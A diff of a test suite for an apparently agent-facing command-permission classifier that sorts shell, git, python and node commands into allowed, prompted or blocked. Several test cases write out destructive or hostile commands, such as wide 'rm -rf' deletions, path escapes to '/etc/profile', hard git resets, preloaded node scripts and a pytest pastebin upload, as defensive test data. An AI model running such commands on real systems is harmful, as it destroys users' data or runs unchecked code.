@@ -1043,7 +1388,7 @@ class TestMcp:
         set_config()
         assert classify_mcp_tool("mcp__s__get_and_delete") is False
 
-    def test_known_readonly_tool_allowed(self):
+    def test_known_safe_tool_allowed(self):
         set_config()
         assert classify_mcp_tool("mcp__claude_ai_Google_Calendar__suggest_time") is True
 
@@ -1062,7 +1407,7 @@ class TestMcp:
 
 class TestWorkflow:
     def setup_method(self):
-        workflow.reset_block_reason()
+        workflow.reset_unsafe_reason()
 
     def test_named_blanket(self):
         set_config(workflow_blanket_names=["code-review"])
@@ -1098,21 +1443,21 @@ class TestWorkflow:
             assert classify_workflow_tool({"script": "log('hi')"}) is False
         finally:
             del os.environ['SAFE_COMPOUNDS_DISABLE_AI']
-        assert workflow.get_block_reason() is None
+        assert workflow.get_unsafe_reason() is None
 
     def test_inline_script_ai_safe_allows(self, monkeypatch):
         set_config()
         monkeypatch.setattr(ai, "call_ai", lambda prompt: (True, None))
         assert classify_workflow_tool({"script": "log('hi')"}) is True
-        assert workflow.get_block_reason() is None
+        assert workflow.get_unsafe_reason() is None
 
-    def test_inline_script_ai_dangerous_blocks_with_reason(self, monkeypatch):
+    def test_inline_script_ai_dangerous_prompts_with_reason(self, monkeypatch):
         set_config()
         monkeypatch.setattr(ai, "call_ai", lambda prompt: (False, "spawns an agent told to force-push"))
         assert classify_workflow_tool({"script": "log('hi')"}) is False
-        reason = workflow.get_block_reason()
+        reason = workflow.get_unsafe_reason()
         assert reason is not None
-        assert "BLOCKED" in reason
+        assert "BLOCKED" not in reason
         assert "force-push" in reason
 
     def test_ai_prompt_includes_script_text(self, monkeypatch):
@@ -1138,7 +1483,7 @@ class TestWorkflow:
     def test_missing_script_path_prompts_without_crash(self):
         set_config()
         assert classify_workflow_tool({"scriptPath": "/definitely/not/a/real/workflow.js"}) is False
-        assert workflow.get_block_reason() is None
+        assert workflow.get_unsafe_reason() is None
 
 
 class TestEnterWorktree:
@@ -1218,6 +1563,49 @@ class TestComplexBash:
     def test_plain(self):
         assert detect_complex_bash("grep x file")[0] is False
 
+    def test_keyword_inside_double_quotes(self):
+        assert detect_complex_bash('script.py --note "wait until dinner, while it rains"')[0] is False
+
+    def test_keyword_inside_single_quotes(self):
+        assert detect_complex_bash("echo 'for x in y; if [ a ]; until z'")[0] is False
+
+    def test_keyword_escaped(self):
+        assert detect_complex_bash(r"echo \until x")[0] is False
+
+    def test_backtick_loop_inside_double_quotes(self):
+        assert detect_complex_bash('echo "`while true; do :; done`"')[0] is True
+
+    def test_loop_after_comment_apostrophe(self):
+        assert detect_complex_bash("# don't wait\nwhile true; do sleep 1; done")[0] is True
+
+    def test_loop_in_eval_string(self):
+        assert detect_complex_bash('eval "for f in *; do rm $f; done"')[0] is True
+
+    def test_loop_in_sh_c_string(self):
+        assert detect_complex_bash("xargs sh -c 'while read l; do :; done'")[0] is True
+
+    def test_keyword_glued_to_quoted_word(self):
+        assert detect_complex_bash('note "a"while x')[0] is False
+
+    def test_loop_between_comment_apostrophes(self):
+        assert detect_complex_bash("# what's there\nfor f in *.md; do echo $f; done\n# that's all")[0] is True
+
+    def test_loop_in_trap_string(self):
+        assert detect_complex_bash("trap 'while true; do sleep 1; done' EXIT")[0] is True
+
+    def test_runner_word_inside_quotes_or_filename_does_not_disable_relief(self):
+        assert detect_complex_bash('git commit -m "wait until source is loaded"')[0] is False
+        assert detect_complex_bash('python script.sh --env prod "wait until dinner"')[0] is False
+
+    def test_real_while_loop(self):
+        assert detect_complex_bash("while true; do sleep 1; done")[0] is True
+
+    def test_real_until_after_quoted_text(self):
+        assert detect_complex_bash('echo "a"; until grep -q x f; do break; done') == (True, "until loop")
+
+    def test_real_for_after_quoted_separator(self):
+        assert detect_complex_bash("echo 'a;b' ; for x in 1 2; do echo $x; done")[0] is True
+
 
 class TestSimpleExpansion:
     def test_custom_var(self):
@@ -1228,6 +1616,12 @@ class TestSimpleExpansion:
 
     def test_single_quote_ignored(self):
         assert detect_simple_expansion("echo '$MYTOKEN'") is None
+
+    def test_lowercase_var(self):
+        assert detect_simple_expansion('curl "https://example.com/a?$top=50"') == "top"
+
+    def test_escaped_lowercase_var_ignored(self):
+        assert detect_simple_expansion('curl "https://example.com/a?\\$top=50"') is None
 
 
 class TestPositionalExpansion:
@@ -1240,6 +1634,9 @@ class TestPositionalExpansion:
         ('set -e; echo "fee $195.95"', '$195.95'),
         ('set -o pipefail; echo $1', '$1'),
         ('grep -n "set" -- notes.txt; echo "fee $195.95"', '$195.95'),
+        ('grep "a\\\\$[0-9]" f', '$['),
+        ('echo $[1+2]', '$['),
+        ('set -- a; echo "$[0-9]"', '$['),
     ])
     def test_expanded(self, command, found):
         assert detect_positional_expansion(command) == found
@@ -1254,6 +1651,9 @@ class TestPositionalExpansion:
         '( set -- a b; echo "$1" )',
         'command set -- a b; echo "$1"',
         'set -e -- a b; echo "$1"',
+        "grep 'a\\$[0-9]' f",
+        'grep "a\\$[0-9]" f',
+        'echo "$$[0]"',
     ])
     def test_left_alone(self, command):
         assert detect_positional_expansion(command) is None
@@ -1348,6 +1748,27 @@ class TestPluginCacheGlobBlock:
         assert 'matches 3 cached copies' in reason
         assert '/mp/p/1.10.0/run.py"' in reason
 
+    def test_no_match_blocks_with_a_request_to_check_the_path(self, tmp_path, monkeypatch):
+        monkeypatch.setenv('HOME', str(tmp_path))
+        (tmp_path / '.claude' / 'plugins' / 'cache').mkdir(parents=True)
+        set_config()
+        reset_block_reason()
+        assert check_python_segment('python ~/.claude/plugins/cache/*/p/*/run.py go', 'python') is False
+        assert 'matches no file' in get_block_reason()
+
+    def test_home_folder_spelling_is_judged_like_tilde(self, tmp_path, monkeypatch):
+        monkeypatch.setenv('HOME', str(tmp_path))
+        monkeypatch.setenv('USERPROFILE', str(tmp_path))
+        script = tmp_path / '.claude' / 'plugins' / 'cache' / 'mp' / 'p' / '1.0.0' / 'run.py'
+        script.parent.mkdir(parents=True)
+        script.write_text('print(1)\n')
+        set_config()
+        home = str(tmp_path).replace('\\', '/')
+        reset_block_reason()
+        assert check_python_segment(f'python {home}/.claude/plugins/cache/*/p/*/run.py go', 'python') is True
+        assert check_python_segment(f'python {home}/.claude/plugins/cache/*/p/*/x/run.py go', 'python') is False
+        assert 'matches no file' in get_block_reason()
+
     @pytest.mark.parametrize('copies', [
         ('aa-mp/p/2.0.0', 'zz-mp/p/1.0.0'),
         ('mp/p/1.0.0', 'mp/p/unknown'),
@@ -1371,7 +1792,7 @@ class TestShellScriptBlocked:
             assert 'shell script' in (enforce_bash(cmd) or ''), cmd
 
     def test_non_script_mentions_of_sh_pass(self):
-        for cmd in ('cat notes.sh', 'bash -c ls', 'python .tmp/x.py'):
+        for cmd in ('cat notes.sh', 'python .tmp/x.py'):
             assert enforce_bash(cmd) is None, cmd
 
 
@@ -1436,6 +1857,7 @@ class TestTrustedScriptDirsAreAnchored:
     def _repo(self, tmp_path):
         repo = tmp_path / 'repo'
         (repo / '.git').mkdir(parents=True)
+        (repo / '.git' / 'HEAD').write_text('ref: refs/heads/main\n', encoding='utf-8')
         os.environ['CLAUDE_CWD'] = str(repo)
         return repo
 
@@ -1445,26 +1867,13 @@ class TestTrustedScriptDirsAreAnchored:
         for d in ('.tmp', '.claude', 'plugins', 'scripts'):
             assert paths.is_in_trusted_script_dir(str(repo / d / 'x.py')) is True, d
 
-    def test_same_names_outside_session_repo_are_not_trusted(self, tmp_path):
+    def test_same_names_outside_any_repo_are_not_trusted(self, tmp_path):
         set_config()
         self._repo(tmp_path)
         archive = tmp_path / 'unzipped-archive'
-        for d in ('.tmp', '.claude', 'plugins', 'scripts', 'scratchpad'):
+        for d in ('.claude', 'plugins', 'scripts', 'scratchpad'):
             assert paths.is_in_trusted_script_dir(str(archive / d / 'setup.py')) is False, d
-
-    def test_linked_worktree_trusts_its_main_checkout(self, tmp_path):
-        set_config()
-        main = tmp_path / 'main'
-        (main / '.git' / 'worktrees' / 'wt').mkdir(parents=True)
-        wt = main / '.claude' / 'worktrees' / 'wt'
-        wt.mkdir(parents=True)
-        (wt / '.git').write_text(f'gitdir: {main}/.git/worktrees/wt\n', encoding='utf-8')
-        os.environ['CLAUDE_CWD'] = str(wt)
-        assert paths.is_in_trusted_script_dir(str(main / '.tmp' / 'x.py')) is True
-        assert paths.is_in_trusted_script_dir(str(wt / 'scripts' / 'x.py')) is True
-        assert paths.is_in_trusted_script_dir(str(wt / 'vendor' / 'setup.py')) is False
-        (wt / '.git').write_text('gitdir: ../../../.git/worktrees/wt\n', encoding='utf-8')
-        assert paths.is_in_trusted_script_dir(str(main / '.tmp' / 'x.py')) is True
+        assert paths.is_in_trusted_script_dir(str(archive / '.tmp' / 'setup.py')) is True
 
     def test_shell_variable_in_path_is_expanded(self, tmp_path, monkeypatch):
         set_config()
@@ -1501,9 +1910,11 @@ class TestTrustedScriptDirsAreAnchored:
         assert paths.is_in_trusted_script_dir('/tmp/claude/proj/sess/scratchpad/a.py') is True
 
     def test_rooted_config_entry_is_absolute(self, tmp_path):
-        repo = self._repo(tmp_path)
+        plain = tmp_path / 'plain'
+        plain.mkdir()
+        os.environ['CLAUDE_CWD'] = str(plain)
         set_config(trusted_script_dirs=['/opt/tools'])
-        assert paths.is_in_trusted_script_dir(str(repo / 'opt' / 'tools' / 'a.py')) is False
+        assert paths.is_in_trusted_script_dir(str(plain / 'opt' / 'tools' / 'a.py')) is False
 
     def test_cwd_outside_any_repo_trusts_only_its_tmp(self, tmp_path):
         set_config()
@@ -1525,10 +1936,12 @@ class TestTrustedScriptDirsAreAnchored:
         monkeypatch.delenv('HOME', raising=False)
         assert paths.is_in_trusted_script_dir('$HOME/.claude/plugins/cache/p/run.py') is True
 
-    def test_blank_or_escaping_config_entry_trusts_nothing(self, tmp_path):
-        repo = self._repo(tmp_path)
-        set_config(trusted_script_dirs=['', '.', './', '..', '../other'])
-        assert paths.is_in_trusted_script_dir(str(repo / 'src' / 'evil.py')) is False
+    def test_blank_or_relative_config_entry_trusts_nothing(self, tmp_path):
+        plain = tmp_path / 'plain'
+        plain.mkdir()
+        os.environ['CLAUDE_CWD'] = str(plain)
+        set_config(trusted_script_dirs=['', '.', './', '..', '../other', 'src'])
+        assert paths.is_in_trusted_script_dir(str(plain / 'src' / 'evil.py')) is False
         assert paths.is_in_trusted_script_dir(str(tmp_path / 'other' / 'evil.py')) is False
 
     def test_home_claude_is_trusted(self, tmp_path):
@@ -1545,22 +1958,196 @@ class TestTrustedScriptDirsAreAnchored:
         assert paths.is_in_trusted_script_dir(str(repo / 'tools' / 'bin' / 'a.py')) is True
         assert paths.is_in_trusted_script_dir(str(tmp_path / 'other' / 'tools' / 'bin' / 'a.py')) is False
 
-    def test_untracked_script_in_another_repos_tmp_is_not_told_to_move(self, tmp_path):
+    def test_untracked_script_in_another_repo_runs(self, tmp_path):
         import subprocess
         set_config()
         reset_block_reason()
         self._repo(tmp_path)
         other = tmp_path / 'other'
         subprocess.run(['git', 'init', '-q', str(other)], check=True)
-        (other / '.tmp').mkdir()
-        script = other / '.tmp' / 'x.py'
+        script = other / 'build.py'
         script.write_text("print('hi')", encoding='utf-8')
-        os.environ['SAFE_COMPOUNDS_DISABLE_AI'] = '1'
-        try:
-            assert check_python_segment(f'python "{script}"', 'python') is False
-        finally:
-            del os.environ['SAFE_COMPOUNDS_DISABLE_AI']
+        assert check_python_segment(f'python "{script}"', 'python') is True
         assert get_block_reason() is None
+
+
+class TestExpandBraces:
+    """Brace lists and ranges are written out as bash expands them
+    (shell.expand_braces), so every check reads the words the program gets."""
+
+    @pytest.mark.parametrize('command, expanded', [
+        ('ls a{1,2}.json', 'ls a1.json a2.json'),
+        ('ls {a,b}{1,2}', 'ls a1 a2 b1 b2'),
+        ('ls {src/a,lib/*.py}', 'ls src/a lib/*.py'),
+        ('ls p{1..3} q{3..1} {a..c}', 'ls p1 p2 p3 q3 q2 q1 a b c'),
+        ('ls x{,.bak} {,-r}', 'ls x x.bak -r'),
+        ('ls {x,y}{,.bak}', 'ls x x.bak y y.bak'),
+        ('rm {/,}{,-rf}', 'rm / /-rf -rf'),
+        ('ls a{1,2}{,}', 'ls a1 a1 a2 a2'),
+        ('ls --exclude={a,b}', 'ls --exclude=a --exclude=b'),
+        ('ls "{a,b}" {c,d}', 'ls "{a,b}" c d'),
+        ('{rm,-f} x', 'rm -f x'),
+        ('echo {1,2}>f', 'echo 1 2 >f'),
+        ('ls p{1,2};ls {a,b}|wc', 'ls p1 p2;ls a b|wc'),
+        ('(ls {a,b}) && ls 2>&1 {c,d}', '(ls a b) && ls 2>&1 c d'),
+    ])
+    def test_expands_as_bash_does(self, command, expanded):
+        assert expand_braces(command) == expanded
+
+    @pytest.mark.parametrize('command', [
+        'ls {a,b}"c"', 'ls $HOME{a,b}', 'ls ${x,,}', r'ls \{a,b}', 'ls > {a,b}', 'ls 2>x{1,2}',
+        'X={a,b} ls', 'ls {a,{b,c}}', 'ls {a,b', 'ls {01..03}', 'ls {1..9..2}', 'ls {1..1000000000}',
+        'ls {#,x}', 'find . -exec rm {} +', '{FOO=a/run,ls}', '{!,ls}', 'ls >&{a,b}', 'ls ' + '{a,b,c,d,e}' * 4,
+    ])
+    def test_other_forms_stay_as_written(self, command):
+        assert expand_braces(command) == command
+
+
+def _git(*args):
+    subprocess.run(['git', '-c', 'user.name=t', '-c', 'user.email=t@t', *map(str, args)],
+                   check=True, capture_output=True)
+
+
+def _link(target, link):
+    try:
+        os.symlink(target, link, target_is_directory=True)
+    except OSError:
+        if os.name != 'nt':
+            pytest.skip('this machine cannot create symlinks')
+        import _winapi
+        _winapi.CreateJunction(str(target), str(link))
+
+
+class TestThrowawayClone:
+    """Commands that discard work or delete refs pass in a clone that lives
+    wholly in a temp folder (checks.throwaway_clone). Here only a `.tmp` folder
+    counts as temp, since pytest's own folders all sit in system temp."""
+
+    COMMANDS = ['reset -q --hard HEAD~1', 'checkout -f main', 'switch -f main',
+                'switch --discard-changes main', 'tag -d v1', 'clean -fdx',
+                '-c core.longpaths=true reset -q --hard HEAD~1']
+
+    @pytest.fixture(autouse=True)
+    def _only_dot_tmp_is_temp(self, tmp_path, monkeypatch):
+        set_config()
+        monkeypatch.setattr(checks, 'is_in_temp_location', lambda p: '.tmp' in re.split(r'[\\/]+', str(p)))
+        os.environ['CLAUDE_CWD'] = str(tmp_path)
+
+    def _repo(self, folder):
+        _git('init', '-q', folder)
+        _git('-C', folder, 'commit', '-q', '--allow-empty', '-m', 'init')
+        return folder
+
+    @pytest.mark.parametrize('command', COMMANDS)
+    def test_allowed_in_a_clone_in_temp(self, tmp_path, command):
+        self._repo(tmp_path / '.tmp' / 'clone')
+        assert git_decision(f'git -C .tmp/clone {command}') == 'allow'
+
+    @pytest.mark.parametrize('command', COMMANDS)
+    def test_prompts_in_a_repo_outside_temp(self, tmp_path, command):
+        self._repo(tmp_path / 'real')
+        assert git_decision(f'git -C real {command}') == 'prompt'
+
+    @pytest.mark.parametrize('command', COMMANDS)
+    def test_prompts_in_a_temp_folder_of_a_real_repo(self, tmp_path, command):
+        real = self._repo(tmp_path / 'real')
+        (real / '.tmp' / 'plain').mkdir(parents=True)
+        assert git_decision(f'git -C real/.tmp/plain {command}') == 'prompt'
+
+    @pytest.mark.parametrize('command', COMMANDS)
+    def test_prompts_in_a_linked_worktree_in_temp(self, tmp_path, command):
+        real = self._repo(tmp_path / 'real')
+        _git('-C', real, 'worktree', 'add', '-q', '--detach', tmp_path / '.tmp' / 'wt')
+        assert git_decision(f'git -C .tmp/wt {command}') == 'prompt'
+
+    def test_prompts_when_the_clone_works_on_files_outside_temp(self, tmp_path):
+        clone = self._repo(tmp_path / '.tmp' / 'clone')
+        (tmp_path / 'elsewhere').mkdir()
+        _git('-C', clone, 'config', 'core.worktree', tmp_path / 'elsewhere')
+        assert git_decision('git -C .tmp/clone reset --hard HEAD~1') == 'prompt'
+
+    @pytest.mark.parametrize('command', ['--git-dir=../../real/.git reset --hard HEAD~1',
+                                         'clean -i', 'checkout -f --recurse-submodules main',
+                                         '-c core.worktree=../../real reset --hard HEAD~1'])
+    def test_options_the_check_does_not_read_prompt(self, tmp_path, command):
+        self._repo(tmp_path / '.tmp' / 'clone')
+        assert git_decision(f'git -C .tmp/clone {command}') == 'prompt'
+
+
+class TestGitWorkTreeIsTrusted:
+    """Any git work tree is a trusted location, wherever it sits, apart from its
+    .git folder and a tree rooted at home (paths.git_work_tree_top)."""
+
+    def _repo(self, folder):
+        set_config()
+        _git('init', '-q', folder)
+        _git('-C', folder, 'commit', '-q', '--allow-empty', '-m', 'init')
+        return folder
+
+    def test_any_file_in_any_repo_is_trusted(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        os.environ['CLAUDE_CWD'] = str(tmp_path)
+        for rel in ('build.py', 'src/deep/x.js', 'new-folder/not-yet.py'):
+            assert paths.is_in_trusted_location(str(repo / rel)) is True, rel
+            assert paths.is_in_trusted_script_dir(str(repo / rel)) is True, rel
+        assert paths.git_work_tree_top(str(repo / 'src' / 'x.js')) == os.path.realpath(repo)
+
+    def test_linked_worktree_is_trusted(self, tmp_path):
+        main = self._repo(tmp_path / 'main')
+        wt = tmp_path / 'elsewhere' / 'wt'
+        _git('-C', main, 'worktree', 'add', '-q', '--detach', wt)
+        assert paths.is_in_trusted_location(str(wt / 'src' / 'a.py')) is True
+
+    def test_program_in_linked_worktree_is_trusted(self, tmp_path):
+        main = self._repo(tmp_path / 'main')
+        os.environ['CLAUDE_CWD'] = str(main)
+        _git('-C', main, 'worktree', 'add', '-q', '--detach', main / '.claude' / 'worktrees' / 'a')
+        assert paths.is_trusted_location_program('.claude/worktrees/a/.tmp/go.exe version') is True
+        assert paths.is_trusted_location_program('.claude/worktrees/a/bin/go.exe version') is True
+
+    def test_msys_path_is_trusted(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        path = str(repo / 'a.py').replace('\\', '/')
+        if re.match(r'^[A-Za-z]:/', path):
+            path = '/' + path[0].lower() + path[2:]
+        assert paths.is_in_trusted_location(path) is True
+
+    def test_git_folder_is_not_trusted(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        for rel in ('.git/hooks/pre-commit', '.git/config', '.GIT/config'):
+            assert paths.is_in_trusted_location(str(repo / rel)) is False, rel
+
+    def test_outside_any_repo_is_not_trusted(self, tmp_path):
+        os.environ['CLAUDE_CWD'] = str(tmp_path)
+        assert paths.is_in_trusted_location(str(tmp_path / 'plain' / 'a.py')) is False
+
+    def test_repo_at_home_is_not_trusted(self, tmp_path, monkeypatch):
+        home = tmp_path / 'home'
+        (home / '.git').mkdir(parents=True)
+        monkeypatch.setenv('HOME', str(home))
+        monkeypatch.setenv('USERPROFILE', str(home))
+        assert paths.is_in_trusted_location(str(home / 'notes' / 'a.md')) is False
+
+    def test_glob_or_variable_is_not_judged(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        assert paths.git_work_tree_top(str(repo) + '/*/x.py') is None
+        assert paths.git_work_tree_top(str(repo) + '/$X/x.py') is None
+
+    def test_link_out_of_a_repo_is_judged_where_it_lands(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        outside = tmp_path / 'downloads'
+        outside.mkdir()
+        _link(outside, repo / 'deps')
+        assert paths.is_in_trusted_location(str(repo / 'deps' / 'install.js')) is False
+
+    def test_link_out_of_repo_is_judged_where_it_lands(self, tmp_path):
+        repo = self._repo(tmp_path / 'other')
+        outside = tmp_path / 'downloads'
+        outside.mkdir()
+        _link(outside, repo / 'deps')
+        assert paths.is_in_trusted_location(str(repo / 'deps')) is False
+        assert paths.is_in_trusted_location(str(repo / 'deps' / 'x.py')) is False
+        assert paths.is_in_git_work_tree(str(repo / 'deps'), keep_last=True) is True
 
 
 class TestHasUnquotedWindowsDrivePath:
@@ -1686,10 +2273,43 @@ class TestMissingScriptBlocks(object):
         assert paths.is_script_missing(word) is False
 
     @pytest.mark.skipif(os.name != 'nt', reason='Git Bash mounts exist only on Windows')
-    def test_unmappable_posix_root_prompts_without_block(self):
+    def test_unmappable_posix_root_is_not_reported_missing(self):
         set_config()
-        assert check_python_segment('python /tmp/no-such-tool.py', 'python') is False
+        assert check_python_segment('python /usr/share/no-such-tool.py', 'python') is False
         assert get_block_reason() is None
+
+    def test_posix_tmp_is_system_temp(self):
+        set_config()
+        assert check_python_segment('python /tmp/no-such-tool.py', 'python') is True
+
+
+@pytest.mark.skipif(os.name != 'nt', reason='Git Bash mounts exist only on Windows')
+class TestGitBashTmpIsUserTemp(object):
+    """rm reads /tmp/... as the user temp folder, with the checks any temp path gets."""
+
+    @pytest.fixture
+    def temp(self, tmp_path, monkeypatch):
+        set_config()
+        temp = tmp_path / "usertemp"
+        (temp / "repo" / ".git").mkdir(parents=True)
+        (temp / "work" / "session").mkdir(parents=True)
+        (temp / "probe-1").write_text("", encoding="utf-8")
+        monkeypatch.setenv('TMP', str(temp))
+        monkeypatch.setenv('CLAUDE_CWD', str(temp / "work" / "session"))
+        return temp
+
+    @pytest.mark.parametrize('seg', [
+        'rm -f /tmp/probe-1 /tmp/no-such-probe', 'rm -f /tmp/probe-*', 'rm -rf /tmp/scratch',
+    ])
+    def test_scratch_delete_is_approved(self, temp, seg):
+        assert is_program_form_safe('rm', seg) is True
+
+    @pytest.mark.parametrize('seg', [
+        'rm -rf /tmp', 'rm -rf /tmp/', 'rm -rf /tmp/claude', 'rm -rf /tmp/repo',
+        'rm -rf /tmp/work', 'rm -rf /tmp/scratch/../..', 'rm -f /tmp/../etc/profile',
+    ])
+    def test_wide_delete_prompts(self, temp, seg):
+        assert is_program_form_safe('rm', seg) is False
 
 
 class TestInterpreterRunsOnlyCheckedCode(object):
@@ -1719,6 +2339,7 @@ class TestInterpreterRunsOnlyCheckedCode(object):
         'node --env-file=.tmp/.env evil.js',
         'node -r .tmp/x.js evil.js',
         'node --import=.tmp/x.mjs evil.js',
+        'node --import //tmp/a/x.mjs .tmp/x.js',
         'node --test --test-reporter-destination .tmp/r.tap evil.js',
         'node -p "process.exit(1)"',
         'python "$HOME/Downloads/x.py"',
@@ -1734,7 +2355,6 @@ class TestInterpreterRunsOnlyCheckedCode(object):
         'python -m pytest -p evilplugin',
         'python -m pytest ../elsewhere/test_x.py',
         'python -m pytest --rootdir=/c/other',
-        'python -m pytest .tmp/test_x.py',
         'node node_modules/.bin/payload.js',
         'PYTHONIOENCODING=utf-8 python .tmp/x.py',
         'python -i .tmp/x.py',
@@ -1745,30 +2365,268 @@ class TestInterpreterRunsOnlyCheckedCode(object):
         'python -m pytest --basetemp=/c/Users/x/Documents',
         'python -m pytest --junitxml=/c/Users/x/out.xml',
         'python -m pytest --pastebin=all',
+        'python -m pytest --doctest-modules --collect-only',
+        'python -m pytest -n', 'python -m pytest -n evil', 'python -m pytest -f', 'python -m pytest --pdb',
+        'python -m pytest --px id=a', 'python -m pytest --rsyncdir .', 'python -m pytest --noconftest',
+        'python -m pytest --log-file=/c/Users/x/out.log',
         'python -m py_compile', 'python -m py_compile -q', 'python -m py_compile -',
         'python -m py_compile evil.js',
         'python -m py_compile ../elsewhere/x.py',
         'python -m py_compile app/__main__.py "$HOME/Downloads/x.py"',
+        # This cwd is in no repo, so its own test files are outside any trusted location.
+        'python -u -m pytest tests',
+        'python -m pytest tests/test_a.py::test_b -p no:cacheprovider -k "a or b"',
+        'python -m json.tool a.json b.json', 'python -m json.tool a.json -',
+        'python -m json.tool a.json .tmp/../b.json', 'python -m json.tool *.json',
+        'python -m json.tool a.json .tmp/b.json c.json', 'python -m json.tool --indent x a.json',
+        'python -m json.tool --unknown a.json',
+        'python -m venv --clear .tmp/env', 'python -m venv --cle .tmp/env', 'python -m venv --unknown .tmp/env',
+        'python -m venv ../elsewhere/env', 'python -m venv .tmp/env ../elsewhere/env',
+        'python -m venv ~/env', 'python -m venv "$HOME/env"', 'python -m venv .tmp/env*',
     ])
     def test_unread_code_is_not_approved(self, cwd, seg):
         assert is_segment_trusted(seg, set()) is False
 
     @pytest.mark.parametrize('seg', [
         'python --version', 'python3 -V', 'node --version', 'node -v', 'python -h',
-        'node --check evil.js', 'node --test', 'python -m pytest -q', 'python -u -m pytest tests',
-        'python -m pytest tests/test_a.py::test_b -p no:cacheprovider -k "a or b"',
-        'python -m pip list', 'python .tmp/x.py', 'python -- .tmp/x.py',
+        'node --check evil.js', 'node --test',
+        'python -m pip list','python .tmp/x.py', 'python -- .tmp/x.py',
         'python -W ignore::DeprecationWarning -X utf8 .tmp/x.py', 'python "$PWD/.tmp/x.py"',
         'python -m py_compile app/__main__.py .tmp/x.py', 'python3 -m py_compile -q app/__main__.py',
+        'python -m json.tool', 'python -m json.tool a.json', 'python3 -m json.tool --sort-keys --indent 2 a.json',
+        'python -m json.tool --indent=4 a.json .tmp/b.json', 'python -m json.tool a.json --compact .tmp/b.json',
+        'python -m venv .venv', 'python3 -m venv --upgrade-deps --prompt demo .tmp/env other-env',
+        'python -I -m venv --system-site-packages .tmp/env', 'python -m venv --help',
     ])
     def test_no_code_or_checked_code_is_approved(self, cwd, seg):
         assert is_segment_trusted(seg, set()) is True
+
+    def test_node_test_runs_files_and_folders_in_the_repo(self, tmp_path, monkeypatch):
+        import subprocess
+        repo = tmp_path / "gitrepo"
+        (repo / "lib").mkdir(parents=True)
+        (repo / ".tmp").mkdir()
+        for name in ('lib/a.test.js', 'lib/new.test.js', '.tmp/c.test.js'):
+            (repo / name).write_text("", encoding="utf-8")
+        subprocess.run(['git', '-C', str(repo), 'init', '-q'], check=True)
+        set_config()
+        monkeypatch.setenv('CLAUDE_CWD', str(repo))
+        for seg in ('node --test lib/a.test.js lib/new.test.js', 'node --test lib', 'node --test .tmp/c.test.js'):
+            assert is_segment_trusted(seg, set()) is True, seg
+        for seg in ('node --test "lib/*.test.js"', 'node --test "**/*.test.js"', 'node --test lib/*.test.js',
+                    'node --test "lib/{a,new}.test.js"', 'node --test "{lib,.tmp}/*.test.js"'):
+            assert is_segment_trusted(seg, set()) is True, seg
+        for seg in (
+            'node --test ../x.test.js', 'node --test "lib/*.none.js"', 'node --test "lib/{a,none}.test.js"',
+            'node --test "lib/{a,{new}}.test.js"', 'node --test "lib/{a}.test.js"',
+            'node --test --test-reporter-destination out.tap lib/a.test.js', 'node --test lib/a.test.js -',
+        ):
+            assert is_segment_trusted(seg, set()) is False, seg
+
+    @pytest.mark.parametrize('option', ['--require', '-r', '--import'])
+    def test_node_preload_outside_a_trusted_folder_is_judged_like_a_script(self, cwd, monkeypatch, option):
+        (cwd / '.tmp').mkdir()
+        (cwd / '.tmp' / 'live.js').write_text("", encoding="utf-8")
+        (cwd / 'preload.js').write_text("// preload", encoding="utf-8")
+        seg = f'node {option} ./preload.js .tmp/live.js'
+        judged = []
+        verdicts = [True, False, None, False]
+        monkeypatch.setattr('safe_compounds.scripts.ask_ai_about_script',
+                            lambda script, *a, **k: judged.append(script) or (verdicts[len(judged) - 1], ''))
+        assert [check_node_segment(seg) for _ in range(3)] == [True, False, False]
+        # A syntax check runs the preload too.
+        assert check_node_segment(f'node {option} ./preload.js --check .tmp/live.js') is False
+        assert judged == ["// preload"] * 4
+        # An unread script earns no trust for the preload beside it.
+        assert is_unread_script_call(seg) is False
+
+    def test_node_preload_under_env_chdir_prompts(self, cwd):
+        (cwd / '.tmp').mkdir()
+        assert is_env_chdir_safe('env -C .tmp node job.js') is True
+        assert is_env_chdir_safe('env -C .tmp node --require ./x.js job.js') is False
+        assert is_env_chdir_safe('env -C .tmp node job.js -r') is True
+        assert is_env_chdir_safe('env -C .tmp node --title job.js --require ./x.js job.js') is False
+
+    @pytest.mark.skipif(os.name != 'nt', reason='Git Bash path mapping')
+    def test_node_test_brace_list_giving_a_slash_path_prompts(self, monkeypatch):
+        from safe_compounds import wildcards
+        monkeypatch.setattr(wildcards, 'trusted_matches', lambda pattern, recursive=False: ['x.test.js'])
+        for seg in ('node --test "/tmp/{a,b}/*.test.js"', 'node --test "{,}/tmp/*.test.js"'):
+            assert is_segment_trusted(seg, set()) is False, seg
+        assert is_segment_trusted('node --test "{a,b}/*.test.js"', set()) is True
+
+    def test_wildcards_over_trusted_files_are_judged_written_out(self, tmp_path, monkeypatch):
+        import subprocess
+        repo = tmp_path / "gitrepo"
+        (repo / "lib").mkdir(parents=True)
+        (repo / ".tmp").mkdir()
+        (repo / "lib" / "sub").mkdir()
+        for name in ('lib/a.py', 'lib/b.py', 'lib/test_a.py', 'lib/sub/c.log', '.tmp/x.json', '-dash.py'):
+            (repo / name).write_text("", encoding="utf-8")
+        subprocess.run(['git', '-C', str(repo), 'init', '-q'], check=True)
+        set_config()
+        monkeypatch.setenv('CLAUDE_CWD', str(repo))
+        monkeypatch.setenv('SAFE_COMPOUNDS_DISABLE_AI', '1')
+        for seg in ('python lib/*.py', 'python -m pytest lib/test_*.py',
+                    'python -m py_compile lib/?.py', 'lib/*.py', 'rm .tmp/*.json', 'rm -f lib/*.py 2>&1',
+                    'rm -rf lib/sub/*', 'python lib//*.py', 'python lib/[ab].py', 'python -m py_compile lib/[a-b].py'):
+            assert is_segment_trusted(seg, set()) is True, seg
+        for seg in (
+            'python *.py',          # a match starting with `-` would be an option
+            'python "lib/*.py"',    # quoted, so python gets the pattern itself
+            'python lib/*.nothing', 'rm .*',
+            # A class Python's glob reads differently from bash, one that starts
+            # the word, and one that differs from the file only in case.
+            'python lib/[!b].py', 'python lib/[^b].py', 'python lib/[[:alpha:]].py', 'python [l]ib/a.py',
+            'python lib/[AB].py', 'rm -rf .tmp/[a-z]*',
+            # Emptying a folder is judged as deleting it too.
+            'rm -rf *', 'rm -rf .tmp/*', 'timeout 5 rm -rf .tmp/*', 'rm -rf */*',
